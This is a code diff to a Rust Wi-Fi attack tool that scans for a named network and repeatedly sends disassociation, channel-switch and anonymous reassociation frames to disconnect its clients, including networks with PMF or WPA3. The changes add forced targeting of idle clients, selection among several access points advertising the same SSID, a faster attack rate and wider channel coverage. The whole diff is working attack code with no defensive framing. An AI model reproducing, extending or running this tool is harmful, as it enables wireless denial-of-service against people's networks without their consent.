@@ -83,7 +83,14 @@ fn main() {
     let mut target = match discover(fd, &cfg) {
         Some(t) => t,
         None => {
-            bad(&format!("SSID '{}' not found.", cfg.ssid));
+            match cfg.bssid {
+                Some(b) => bad(&format!(
+                    "BSSID {} for SSID '{}' not found.",
+                    fmt_mac(&b),
+                    cfg.ssid
+                )),
+                None => bad(&format!("SSID '{}' not found.", cfg.ssid)),
+            }
             cleanup(fd, &cfg, monitor_set);
             exit(1);
         }
@@ -105,9 +112,17 @@ fn main() {
 fn run(fd: RawFd, cfg: &Config, target: &mut Target, whitelist: &std::collections::HashSet<Mac>) {
     let ap = target.bssid;
     let mut clients: HashMap<Mac, u64> = HashMap::new();
+    // Forced targets: attacked every round whether or not we ever see them
+    // transmit (covers an idle client that never shows up in a data frame).
+    for c in &cfg.clients {
+        clients.insert(*c, 0);
+        info(&format!("Forced target: {}", bold(&fmt_mac(c))));
+    }
     let mut seq: u16 = 0;
     let mut round: u64 = 0;
-    let sleep_dur = Duration::from_secs_f64(cfg.sleep.max(0.05));
+    let sleep_dur = Duration::from_secs_f64(cfg.sleep.max(0.01));
+    // Round frequency varies with --sleep; log roughly once a second either way.
+    let log_every = (1.0 / sleep_dur.as_secs_f64()).round().max(1.0) as u64;
     let mut last = Instant::now()
         .checked_sub(sleep_dur)
         .unwrap_or_else(Instant::now);
@@ -134,8 +149,11 @@ fn run(fd: RawFd, cfg: &Config, target: &mut Target, whitelist: &std::collection
                             }
                         }
                     } else if let Some(c) = dot11::data_client(frame, &ap) {
-                        if c != ap && !whitelist.contains(&c) && clients.insert(c, 0).is_none() {
-                            info(&format!("New client  : {}", bold(&fmt_mac(&c))));
+                        if c != ap && !whitelist.contains(&c) {
+                            if let std::collections::hash_map::Entry::Vacant(e) = clients.entry(c) {
+                                e.insert(0);
+                                info(&format!("New client  : {}", bold(&fmt_mac(&c))));
+                            }
                         }
                     }
                 }
@@ -145,7 +163,7 @@ fn run(fd: RawFd, cfg: &Config, target: &mut Target, whitelist: &std::collection
 
         if !cfg.scan_only && last.elapsed() >= sleep_dur {
             round += 1;
-            attack_round(fd, cfg, target, &mut clients, &mut seq, round);
+            attack_round(fd, cfg, target, &mut clients, &mut seq, round, log_every);
             last = Instant::now();
         } else {
             std::thread::sleep(Duration::from_millis(3));
@@ -163,6 +181,7 @@ fn attack_round(
     clients: &mut HashMap<Mac, u64>,
     seq: &mut u16,
     round: u64,
+    log_every: u64,
 ) {
     let ap = target.bssid;
     let protected = target.pmf || target.wpa3;
@@ -193,7 +212,7 @@ fn attack_round(
                 net::send(fd, &frames::anon_reassociation(&ap, &target.ssid, *seq));
             }
         }
-        if round % 5 == 1 {
+        if round.is_multiple_of(log_every) {
             kick(&format!(
                 "PMF-resistant sweep: CSA -> ch {}, anonymous reassoc on {}",
                 cfg.csa_channel,
@@ -223,7 +242,9 @@ fn attack_round(
             }
             let n = clients.get_mut(c).unwrap();
             *n += 1;
-            kick(&format!("Kicked {}  (burst #{})", bold(&fmt_mac(c)), n));
+            if round.is_multiple_of(log_every) {
+                kick(&format!("Kicked {}  (bursts: {})", bold(&fmt_mac(c)), n));
+            }
         }
         if cfg.broadcast || macs.is_empty() {
             for _ in 0..cfg.count {
@@ -242,21 +263,24 @@ fn discover(fd: RawFd, cfg: &Config) -> Option<Target> {
         Some(c) => vec![c],
         None => default_channels(),
     };
-    let fixed = channels.len() == 1;
-    let dwell = if fixed {
-        Duration::from_millis(2000)
+    let dwell = if channels.len() == 1 {
+        Duration::from_millis(1500)
     } else {
-        Duration::from_millis(250)
+        Duration::from_millis(300)
     };
-    if !fixed {
-        info(&format!(
-            "Scanning {} channels for the target...",
-            channels.len()
-        ));
-    }
+    info(&format!(
+        "Scanning for '{}' across {} channel(s)...",
+        cfg.ssid,
+        channels.len()
+    ));
 
+    // Collect every BSSID that advertises the SSID, keyed by BSSID, so a
+    // band-steered or mesh network doesn't get reduced to whichever radio we
+    // happened to hear first. Two passes to catch slow or 5 GHz beacons.
+    let mut found: HashMap<Mac, Target> = HashMap::new();
     let mut buf = [0u8; 4096];
-    for _sweep in 0..8 {
+
+    for _sweep in 0..2 {
         for &ch in &channels {
             if STOP.load(Ordering::SeqCst) {
                 return None;
@@ -267,17 +291,23 @@ fn discover(fd: RawFd, cfg: &Config) -> Option<Target> {
                 match net::recv(fd, &mut buf) {
                     Some(n) => {
                         if let Some(bi) = dot11::parse_beacon(&buf[..n]) {
-                            if !bi.ssid.is_empty() && bi.ssid == cfg.ssid {
-                                let channel = if bi.channel > 0 { bi.channel } else { ch };
-                                return Some(Target {
-                                    bssid: bi.bssid,
-                                    ssid: bi.ssid,
-                                    channel,
-                                    pmf: bi.pmf,
-                                    wpa3: bi.wpa3,
-                                    rsn_ie: bi.rsn_ie,
-                                });
+                            if bi.ssid.is_empty() || bi.ssid != cfg.ssid {
+                                continue;
                             }
+                            let channel = if bi.channel > 0 { bi.channel } else { ch };
+                            let t = Target {
+                                bssid: bi.bssid,
+                                ssid: bi.ssid,
+                                channel,
+                                pmf: bi.pmf,
+                                wpa3: bi.wpa3,
+                                rsn_ie: bi.rsn_ie,
+                            };
+                            // An explicit BSSID is all we need; grab it and go.
+                            if cfg.bssid == Some(t.bssid) {
+                                return Some(t);
+                            }
+                            found.insert(t.bssid, t);
                         }
                     }
                     None => std::thread::sleep(Duration::from_millis(2)),
@@ -285,23 +315,97 @@ fn discover(fd: RawFd, cfg: &Config) -> Option<Target> {
             }
         }
     }
-    None
+
+    select_target(found, cfg)
 }
 
-fn announce_target(t: &Target, cfg: &Config) {
-    let sec = if t.wpa3 {
+/// Pick one AP out of everything discovered for the SSID.
+fn select_target(found: HashMap<Mac, Target>, cfg: &Config) -> Option<Target> {
+    // If a specific BSSID was requested we only reach here when it was unseen.
+    if cfg.bssid.is_some() {
+        return None;
+    }
+
+    let mut aps: Vec<Target> = found.into_values().collect();
+    if aps.is_empty() {
+        return None;
+    }
+    if aps.len() == 1 {
+        return aps.pop();
+    }
+
+    aps.sort_by_key(|t| t.channel);
+    warn(&format!(
+        "{} APs advertise '{}' (band-steering or mesh):",
+        aps.len(),
+        cfg.ssid
+    ));
+    for (i, t) in aps.iter().enumerate() {
+        println!(
+            "    [{}] {}  ch {:<3} {:<7} [{}]",
+            i + 1,
+            fmt_mac(&t.bssid),
+            t.channel,
+            band(t.channel),
+            sec_label(t.pmf, t.wpa3)
+        );
+    }
+
+    let idx = if unsafe { libc::isatty(0) } == 1 {
+        prompt_index(aps.len())
+    } else {
+        warn("Non-interactive: using [1]. Pass --bssid to target a specific AP.");
+        0
+    };
+    Some(aps.swap_remove(idx))
+}
+
+fn prompt_index(n: usize) -> usize {
+    use std::io::Write;
+    loop {
+        print!("  Select AP [1-{n}] (Enter = 1): ");
+        let _ = std::io::stdout().flush();
+        let mut line = String::new();
+        if std::io::stdin().read_line(&mut line).is_err() {
+            return 0;
+        }
+        let s = line.trim();
+        if s.is_empty() {
+            return 0;
+        }
+        match s.parse::<usize>() {
+            Ok(v) if (1..=n).contains(&v) => return v - 1,
+            _ => warn("Invalid selection."),
+        }
+    }
+}
+
+fn band(ch: u8) -> &'static str {
+    if ch <= 14 {
+        "2.4GHz"
+    } else {
+        "5GHz"
+    }
+}
+
+fn sec_label(pmf: bool, wpa3: bool) -> &'static str {
+    if wpa3 {
         "WPA3/SAE"
-    } else if t.pmf {
+    } else if pmf {
         "WPA2+PMF"
     } else {
         "WPA/WPA2"
-    };
+    }
+}
+
+fn announce_target(t: &Target, cfg: &Config) {
     good(&format!(
-        "Target {}  BSSID {}  ch {}  [{}]",
+        "Target {}  BSSID {}  ch {} {}  [{}]",
         bold(&t.ssid),
         fmt_mac(&t.bssid),
         t.channel,
-        sec
+        band(t.channel),
+        sec_label(t.pmf, t.wpa3)
     ));
 
     if cfg.scan_only {
@@ -384,7 +488,10 @@ fn restore_managed(iface: &str) {
 }
 
 fn default_channels() -> Vec<u8> {
+    // 2.4 GHz plus the non-DFS 5 GHz channels. DFS channels are skipped: they
+    // slow the sweep a lot and home APs rarely use them. Use -c to lock a
+    // known channel (including DFS) instantly.
     let mut ch: Vec<u8> = (1..=13).collect();
-    ch.extend_from_slice(&[36, 40, 44, 48, 149, 153, 157, 161]);
+    ch.extend_from_slice(&[36, 40, 44, 48, 149, 153, 157, 161, 165]);
     ch
 }
